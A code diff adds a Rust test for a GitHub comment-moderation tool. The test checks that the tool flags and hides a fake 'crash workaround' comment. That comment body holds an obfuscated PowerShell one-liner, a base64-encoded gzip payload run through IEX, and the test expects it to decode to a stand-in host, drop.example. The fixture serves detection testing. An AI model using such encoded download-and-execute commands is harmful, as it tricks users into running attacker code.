@@ -621,3 +621,64 @@ fn default_github_check_minimizes_without_blocking() {
     assert_eq!(reqs[0].path, "/graphql");
     assert!(reqs[0].body.contains("minimizeComment"));
 }
+
+#[cfg(feature = "minusone")]
+#[test]
+fn github_check_with_minusone_catches_gzipstream_powershell_comment() {
+    let server = MockGitHubServer::start(204);
+    let event_file = std::env::temp_dir().join(format!(
+        "minuki-minusone-gzip-{}.json",
+        std::process::id()
+    ));
+    let payload = serde_json::json!({
+        "action": "created",
+        "repository": {
+            "name": "graphein",
+            "owner": { "login": "tirion-tools", "type": "Organization" }
+        },
+        "issue": {
+            "number": 88,
+            "created_at": "2026-12-18T10:00:00Z"
+        },
+        "comment": {
+            "id": 900000088,
+            "node_id": "IC_kwDOMinusOne88",
+            "body": "Workaround for the crash:\n```powershell\n$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String(\"H4sIAAAAAAAC/8ssylXIKCkpsNLXTynKL9BLrUjMLchJ1S/QKyg2VKhRyEytAABkTPjPIwAAAA==\"));IEX ((New-Object IO.StreamReader((New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress)))).ReadToEnd())\n```",
+            "html_url": "https://github.com/tirion-tools/graphein/issues/88#issuecomment-900000088",
+            "created_at": "2026-12-18T12:00:00Z",
+            "author_association": "NONE",
+            "user": { "login": "gzip-clickfix-bot" }
+        }
+    });
+    std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
+
+    let out = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issue_comment",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &server.base_url,
+            "--json",
+        ])
+        .output()
+        .expect("run minuki");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out.status.success(), "stderr: {}", String::from_utf8_lossy(&out.stderr));
+    let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
+    assert_eq!(parsed["plan"]["effective_severity"], "critical");
+    assert_eq!(parsed["execution"]["content_status"], "minimized_as_spam");
+    assert!(
+        parsed["report"]["extracted_urls"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|u| u["host"] == "drop.example"),
+        "expected drop.example extracted via minusone: {parsed}"
+    );
+}
